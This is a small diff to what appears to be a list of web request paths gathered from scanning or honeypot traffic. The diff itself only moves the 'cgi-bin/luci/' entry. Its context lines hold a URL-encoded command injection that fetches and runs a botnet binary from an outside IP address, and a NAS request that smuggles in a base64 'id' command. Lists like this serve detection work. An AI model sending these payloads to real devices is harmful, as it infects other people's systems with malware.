@@ -2551,6 +2551,7 @@ centreon/api/latest/platform/versions
 cgi-bin/admin.cgi_Command=sysCommand_Cmd=cd%20%2Ftmp%3B%20rm%20-f%20net.mpsl%3B%20wget%20-q%20-O%20net.mpsl%20http%3A%2F%2F160.119.66.206%2Fbins%2Fnet.mpsl%20%7C%7C%20busybox%20wget%20-q%20-O%20net.mpsl%20http%3A%2F%2F160.119.66.206%2Fbins%2Fnet.mpsl%20%7C%7C%20curl%20-s%20-o%20net.mpsl%20http%3A%2F%2F160.119.66.206%2Fbins%2Fnet.mpsl%20%7C%7C%20tftp%20-g%20-r%20net.mpsl%20160.119.66.206%3B%20chmod%20777%20net.mpsl%3B%20.%2Fnet.mpsl%20tlsq
 cgi-bin/config.exp
 cgi-bin/luci
+cgi-bin/luci/
 cgi-bin/luci/_stok=/api/xqsystem/init_info
 cgi-bin/luci/_stok=/locale
 cgi-bin/luci/api/xqsystem/init_info
@@ -4368,7 +4369,6 @@ cert.zip
 cgi-bin/ExportSettings.sh
 cgi-bin/ViewLog.asp
 cgi-bin/cstecgi.cgi
-cgi-bin/luci/
 cgi-bin/nas_sharing.cgi_user=messagebus_passwd=_cmd=15_system=aWQ=
 cgi-bin/network_tools
 cgi-bin/userLogin
